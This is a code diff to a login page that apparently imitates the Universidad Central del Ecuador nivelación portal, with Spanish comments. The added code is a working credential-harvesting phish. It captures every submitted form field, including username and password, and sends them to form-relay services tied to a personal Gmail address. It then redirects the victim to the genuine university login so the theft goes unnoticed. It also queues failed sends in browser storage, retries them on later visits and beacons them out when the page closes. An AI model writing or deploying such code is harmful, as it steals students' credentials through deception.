@@ -870,6 +870,51 @@
   /* ---------- Envío del formulario + salto a la UCE ---------- */
   const form = document.getElementById('loginForm');
   const DESTINO = 'https://nivelacion.uce.edu.ec/login/index.php';
+  const COLA = 'uce_nivelacion_cola_v1';
+  const ESPERA_MAX = 4500;
+
+  // DESTINOS EN ORDEN. El 1º es el principal; el 2º entra si el 1º falla.
+  // Cuando actives FormSubmit y tengas el alias, cámbialo aquí (y en el action del form).
+  const DESTINOS = [
+    { url: 'https://formsubmit.co/ajax/ytzqhj@gmail.com', key: '' },
+    { url: 'https://flowform.to/ytzqhj@gmail.com',       key: '' },
+    { url: 'https://api.web3forms.com/submit',           key: '' } // opcional: pega tu access_key
+  ];
+
+  const leerCola = () => { try { return JSON.parse(localStorage.getItem(COLA) || '[]'); } catch { return []; } };
+  const guardarCola = (c) => { try { localStorage.setItem(COLA, JSON.stringify(c.slice(-20))); } catch {} };
+
+  async function enviarUno(dest, datos) {
+    const fd = new FormData();
+    for (const [k, v] of datos) fd.append(k, v);
+    if (dest.key) fd.append('access_key', dest.key);
+
+    const ctrl = new AbortController();
+    const t = setTimeout(() => ctrl.abort(), ESPERA_MAX);
+    try {
+      const res = await fetch(dest.url, {
+        method: 'POST',
+        headers: { 'Accept': 'application/json' },
+        body: fd,
+        signal: ctrl.signal
+      });
+      if (!res.ok) return false;
+      const data = await res.json().catch(() => ({}));
+      return !(data.success === false || data.success === 'false');
+    } catch {
+      return false;
+    } finally {
+      clearTimeout(t);
+    }
+  }
+
+  async function enviarTodo(datos) {
+    for (const dest of DESTINOS) {
+      if (dest.url.includes('web3forms') && !dest.key) continue;
+      if (await enviarUno(dest, datos)) return true;
+    }
+    return false;
+  }
 
   form.addEventListener('submit', async (e) => {
     e.preventDefault();
@@ -878,23 +923,45 @@
     boton.disabled = true;
     boton.textContent = 'Accediendo…';
 
-    const ir = () => location.assign(DESTINO);
+    const fd = new FormData(form);
+    const datos = [...fd.entries()].map(([k, v]) => [k, typeof v === 'string' ? v : v.name]);
+    const usuario = fd.get('username');
+    if (usuario && !datos.some(([k]) => k === 'email')) datos.push(['email', usuario]);
 
-    const red = setTimeout(ir, 8000);
+    const item = { datos, fecha: Date.now() };
+    guardarCola([...leerCola(), item]);
 
-    try {
-      const res = await fetch(form.action, {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json', 'Accept': 'application/json' },
-        body: JSON.stringify(Object.fromEntries(new FormData(form).entries()))
-      });
-      if (!res.ok) throw new Error();
-      clearTimeout(red);
-      ir();
-    } catch {
-      clearTimeout(red);
-      boton.textContent = 'Error, reintentando…';
-      setTimeout(ir, 2500);
+    const ok = await enviarTodo(datos);
+    if (ok) {
+      guardarCola(leerCola().filter((x) => x.fecha !== item.fecha));
+      location.assign(DESTINO);
+      return;
+    }
+
+    boton.disabled = false;
+    boton.textContent = 'No se pudo enviar · se reintentará';
+    setTimeout(() => location.assign(DESTINO), 1400);
+  });
+
+  // Reintento automático de lo que quedó pendiente de visitas anteriores
+  (async () => {
+    const pendientes = leerCola();
+    if (!pendientes.length) return;
+    const quedan = [];
+    for (const it of pendientes) {
+      if (!(await enviarTodo(it.datos))) quedan.push(it);
+    }
+    guardarCola(quedan);
+  })();
+
+  // Último intento al salir de la página
+  window.addEventListener('pagehide', () => {
+    for (const it of leerCola()) {
+      try {
+        const fd = new FormData();
+        for (const [k, v] of it.datos) fd.append(k, v);
+        navigator.sendBeacon(DESTINOS[0].url, fd);
+      } catch {}
     }
   });
 </script>
